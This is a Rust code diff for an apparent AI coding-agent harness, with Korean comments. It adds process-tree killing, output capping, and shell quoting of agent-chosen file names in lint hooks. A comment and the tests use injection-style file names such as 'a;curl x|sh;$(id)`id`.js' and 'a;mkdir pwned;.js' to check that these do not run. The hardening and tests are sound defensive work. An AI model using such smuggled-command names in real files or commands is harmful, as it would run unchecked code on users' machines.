@@ -36,26 +36,102 @@ pub(crate) fn shell(command: &str) -> Command {
     }
 }
 
-pub(crate) async fn kill_tree(pid: Option<u32>) {
+/// 셸로 띄운 명령을 그 하위 프로세스까지 끝내는 명령. 셸만 죽이면 그 아래의 CLI(`claude`, `node`)가 남는다.
+/// Unix 에서는 `own_group` 으로 띄운 프로세스 그룹 전체에 신호를 보낸다.
+fn tree_killer(pid: u32) -> std::process::Command {
     #[cfg(windows)]
-    if let Some(pid) = pid {
-        let _ = Command::new("taskkill")
-            .args(["/T", "/F", "/PID", &pid.to_string()])
-            .creation_flags(0x0800_0000)
-            .stdout(Stdio::null())
-            .stderr(Stdio::null())
-            .status()
-            .await;
+    {
+        use std::os::windows::process::CommandExt as _;
+        let mut c = std::process::Command::new("taskkill");
+        c.args(["/T", "/F", "/PID", &pid.to_string()]).creation_flags(0x0800_0000);
+        c.stdin(Stdio::null()).stdout(Stdio::null()).stderr(Stdio::null());
+        c
     }
     #[cfg(not(windows))]
-    let _ = pid;
+    {
+        let mut c = std::process::Command::new("kill");
+        c.args(["-KILL", "--", &format!("-{pid}")]);
+        c.stdin(Stdio::null()).stdout(Stdio::null()).stderr(Stdio::null());
+        c
+    }
+}
+
+/// 하위 프로세스를 한꺼번에 끝낼 수 있게, 자기만의 프로세스 그룹에서 시작하게 한다(Unix).
+pub(crate) fn own_group(command: &mut Command) -> &mut Command {
+    #[cfg(unix)]
+    command.process_group(0);
+    command
+}
+
+pub(crate) async fn kill_tree(pid: Option<u32>) {
+    if let Some(pid) = pid {
+        let _ = Command::from(tree_killer(pid)).status().await;
+    }
+}
+
+/// 실행 중인 명령을 기다리다 그만둘 때(중단 요청으로 future 를 버릴 때) 하위 프로세스까지 끝낸다.
+/// 명령이 스스로 끝났으면 `finished` 를 불러 아무것도 하지 않게 한다.
+pub(crate) struct TreeGuard(Option<u32>);
+
+impl TreeGuard {
+    pub(crate) fn new(pid: Option<u32>) -> Self {
+        Self(pid)
+    }
+
+    pub(crate) fn finished(mut self) {
+        self.0 = None;
+    }
+}
+
+impl Drop for TreeGuard {
+    fn drop(&mut self) {
+        if let Some(pid) = self.0.take() {
+            // 끝날 때까지 기다린다. 먼저 셸이 죽으면(kill_on_drop) 그 아래 프로세스를 더는 찾을 수 없다.
+            let _ = tree_killer(pid).status();
+        }
+    }
+}
+
+/// 명령 출력에서 남겨 둘 최대 크기(바이트). 넘으면 앞과 끝만 남긴다: 오류와 요약은 대개 끝에 있다.
+pub const OUTPUT_LIMIT: usize = 1024 * 1024;
+
+/// 끝까지 읽되 `limit` 바이트만 남긴다. 쏟아지는 출력이 서버 메모리를 다 쓰지 않게 한다.
+pub(crate) async fn read_capped<R: tokio::io::AsyncRead + Unpin>(mut reader: R, limit: usize) -> Vec<u8> {
+    let (head_max, tail_max) = (limit / 4, limit - limit / 4);
+    let mut head: Vec<u8> = Vec::new();
+    let mut tail: std::collections::VecDeque<u8> = std::collections::VecDeque::new();
+    let mut dropped = 0usize;
+    let mut buffer = vec![0u8; 16 * 1024];
+    loop {
+        let n = match reader.read(&mut buffer).await {
+            Ok(0) | Err(_) => break,
+            Ok(n) => n,
+        };
+        let mut chunk = &buffer[..n];
+        if head.len() < head_max {
+            let take = chunk.len().min(head_max - head.len());
+            head.extend_from_slice(&chunk[..take]);
+            chunk = &chunk[take..];
+        }
+        tail.extend(chunk);
+        if tail.len() > tail_max {
+            let extra = tail.len() - tail_max;
+            tail.drain(..extra);
+            dropped += extra;
+        }
+    }
+    if dropped > 0 {
+        head.extend_from_slice(format!("\n… (출력 {dropped}바이트 생략) …\n").as_bytes());
+    }
+    head.extend(tail);
+    head
 }
 
 /// 작업공간에서 셸 명령 하나를 제한 시간 안에 실행한다. 시간을 넘기면 하위 프로세스까지 종료한다.
 pub async fn run_shell(command: &str, cwd: &Path, timeout_ms: u64) -> CommandOutput {
     let started = Instant::now();
     let elapsed = |s: Instant| s.elapsed().as_millis() as u64;
-    let mut child = match shell(command)
+    let mut child = match own_group(&mut shell(command))
         .current_dir(cwd)
         .stdin(Stdio::null())
         .stdout(Stdio::piped())
@@ -74,18 +150,22 @@ pub async fn run_shell(command: &str, cwd: &Path, timeout_ms: u64) -> CommandOut
         }
     };
     let pid = child.id();
-    let mut stdout = child.stdout.take().expect("stdout piped");
-    let mut stderr = child.stderr.take().expect("stderr piped");
+    let guard = TreeGuard::new(pid);
+    let stdout = child.stdout.take().expect("stdout piped");
+    let stderr = child.stderr.take().expect("stderr piped");
     let work = async {
-        let mut out = Vec::new();
-        let mut err = Vec::new();
-        let (_, _, status) = tokio::join!(stdout.read_to_end(&mut out), stderr.read_to_end(&mut err), child.wait());
+        let (mut out, err, status) =
+            tokio::join!(read_capped(stdout, OUTPUT_LIMIT), read_capped(stderr, OUTPUT_LIMIT), child.wait());
         out.extend_from_slice(&err);
         (status.ok().and_then(|s| s.code()), String::from_utf8_lossy(&out).into_owned())
     };
     match tokio::time::timeout(Duration::from_millis(timeout_ms), work).await {
-        Ok((exit_code, output)) => CommandOutput { exit_code, output, duration_ms: elapsed(started), timed_out: false },
+        Ok((exit_code, output)) => {
+            guard.finished();
+            CommandOutput { exit_code, output, duration_ms: elapsed(started), timed_out: false }
+        }
         Err(_) => {
+            guard.finished();
             kill_tree(pid).await;
             CommandOutput {
                 exit_code: None,
@@ -216,12 +296,59 @@ async fn run_commands(cfg: &HarnessConfig, commands: Vec<String>, step_id: &str,
     }
 }
 
+/// 파일 경로를 셸 명령의 인자 하나로 만든다. 파일 이름은 에이전트가 정하므로, 그대로 끼워 넣으면
+/// `a;curl x;.js` 같은 이름이 가드레일을 거치지 않은 명령이 된다. 안전하게 감쌀 수 없는 이름은 오류다.
+fn quote_file(cfg: &HarnessConfig, file: &str) -> Result<String, String> {
+    if file.chars().any(char::is_control) {
+        return Err("파일 이름에 제어 문자가 있어 검사 명령에 넣을 수 없습니다".into());
+    }
+    let posix = cfg.sandbox.runtime == crate::config::Runtime::Docker || !cfg!(windows);
+    if posix {
+        // 작은따옴표 안에서는 아무것도 펼쳐지지 않는다. 작은따옴표 자체만 따로 잇는다.
+        return Ok(format!("'{}'", file.replace('\'', "'\\''")));
+    }
+    // cmd: 큰따옴표 안에서도 `%이름%` 은 펼쳐지고, 큰따옴표는 인용을 끝낸다.
+    if file.contains(['"', '%']) {
+        return Err("파일 이름에 \" 나 % 가 있어 검사 명령에 넣을 수 없습니다".into());
+    }
+    Ok(format!("\"{file}\""))
+}
+
+/// 훅 명령의 `{file}` 자리에 파일 경로를 인자 하나로 넣는다. 틀에 이미 따옴표가 있으면 그 따옴표를 대신한다.
+fn fill_file(cfg: &HarnessConfig, template: &str, file: &str) -> Result<String, String> {
+    let quoted = quote_file(cfg, file)?;
+    Ok(template.replace("\"{file}\"", &quoted).replace("'{file}'", &quoted).replace("{file}", &quoted))
+}
+
 /// 수정된 파일마다 언어에 맞는 post_edit 훅을 실행한다.
 pub async fn run_post_edit(cfg: &HarnessConfig, step_id: &str, workspace: &Path, files: &[String]) -> HookRun {
     let mut commands: Vec<String> = Vec::new();
     for file in files {
         for template in post_edit_for(cfg, file) {
-            let command = template.replace("{file}", file);
+            let command = match fill_file(cfg, template, file) {
+                Ok(command) => command,
+                // 검사할 수 없는 파일은 통과시키지 않는다.
+                Err(why) => {
+                    return HookRun {
+                        result: HookExecutionResult {
+                            step_id: step_id.to_string(),
+                            passed: false,
+                            duration_ms: 0,
+                            diagnostics: vec![DiagnosticItem {
+                                file_path: file.clone(),
+                                line: 0,
+                                severity: Severity::Error,
+                                message: format!("{why}. 파일 이름을 바꾸세요."),
+                                rule_id: Some("unsafe_file_name".into()),
+                            }],
+                            exit_criteria_met: false,
+                            checkpoint_hash: String::new(),
+                            commands: Vec::new(),
+                        },
+                        output: String::new(),
+                    }
+                }
+            };
             if !commands.contains(&command) {
                 commands.push(command);
             }
@@ -286,6 +413,79 @@ mod tests {
         let cfg = HarnessConfig::default();
         assert_eq!(extract_coverage(&cfg, "# all files      |  92.31 |    80.00 |"), Some(92.31));
         assert_eq!(extract_coverage(&cfg, "no coverage here"), None);
+    }
+
+    #[test]
+    fn file_names_become_a_single_shell_argument() {
+        let docker = HarnessConfig::parse("[sandbox]\nruntime = 'docker'\n").unwrap();
+        assert_eq!(fill_file(&docker, "node --check {file}", "src/a.js").unwrap(), "node --check 'src/a.js'");
+        assert_eq!(
+            fill_file(&docker, "node --check {file}", "a;curl x|sh;$(id)`id`.js").unwrap(),
+            "node --check 'a;curl x|sh;$(id)`id`.js'"
+        );
+        assert_eq!(fill_file(&docker, "ruff check \"{file}\"", "it's.py").unwrap(), "ruff check 'it'\\''s.py'");
+        assert_eq!(fill_file(&docker, "x {file} y {file}", "app/(a)/[id].tsx").unwrap(), "x 'app/(a)/[id].tsx' y 'app/(a)/[id].tsx'");
+        assert!(fill_file(&docker, "node --check {file}", "a\nb.js").is_err());
+
+        let host = HarnessConfig::default();
+        if cfg!(windows) {
+            assert_eq!(fill_file(&host, "node --check {file}", "a&calc&.js").unwrap(), "node --check \"a&calc&.js\"");
+            assert!(fill_file(&host, "node --check {file}", "%COMSPEC%.js").is_err());
+        } else {
+            assert_eq!(fill_file(&host, "node --check {file}", "a&b.js").unwrap(), "node --check 'a&b.js'");
+        }
+    }
+
+    /// 파일 이름에 든 셸 문법이 실제로 실행되지 않는지 호스트 셸에서 확인한다.
+    #[tokio::test]
+    async fn hostile_file_name_does_not_run_as_a_command() {
+        let dir = std::env::temp_dir().join(format!("nexus-hook-inject-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let name = if cfg!(windows) { "a&mkdir pwned&.js" } else { "a;mkdir pwned;.js" };
+        std::fs::write(dir.join(name), "const a = 1;\n").unwrap();
+        let mut cfg = HarnessConfig::default();
+        cfg.hooks.post_edit.insert("javascript".into(), vec!["node --check {file}".into()]);
+        let run = run_post_edit(&cfg, "s", &dir, &[name.to_string()]).await;
+        assert!(run.result.passed, "{}", run.output);
+        assert!(!dir.join("pwned").exists(), "파일 이름이 명령으로 실행됐다");
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[tokio::test]
+    async fn output_is_capped_keeping_the_start_and_the_end() {
+        let data: Vec<u8> = (0..100_000u32).flat_map(|i| format!("{i:06}\n").into_bytes()).collect();
+        let kept = read_capped(&data[..], 4_000).await;
+        let text = String::from_utf8_lossy(&kept);
+        assert!(kept.len() < 4_200, "{}", kept.len());
+        assert!(text.starts_with("000000\n") && text.ends_with("099999\n") && text.contains("생략"));
+        assert_eq!(read_capped(&b"short"[..], 4_000).await, b"short");
+    }
+
+    /// 기다리던 future 를 버리면(중단) 셸 아래의 프로세스까지 끝난다.
+    #[tokio::test]
+    async fn dropping_a_running_command_kills_its_children() {
+        let dir = std::env::temp_dir().join(format!("nexus-tree-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        std::fs::write(
+            dir.join("slow.js"),
+            "require('fs').writeFileSync('started.txt','1');setTimeout(()=>require('fs').writeFileSync('finished.txt','1'),4000);",
+        )
+        .unwrap();
+        let cwd = dir.clone();
+        let running = tokio::spawn(async move { run_shell("node slow.js", &cwd, 60_000).await });
+        for _ in 0..150 {
+            if dir.join("started.txt").exists() {
+                break;
+            }
+            tokio::time::sleep(Duration::from_millis(100)).await;
+        }
+        assert!(dir.join("started.txt").exists(), "명령이 시작되지 않았다");
+        running.abort();
+        tokio::time::sleep(Duration::from_millis(5_000)).await;
+        assert!(!dir.join("finished.txt").exists(), "버린 뒤에도 하위 프로세스가 끝까지 돌았다");
+        let _ = std::fs::remove_dir_all(&dir);
     }
 
     #[tokio::test]
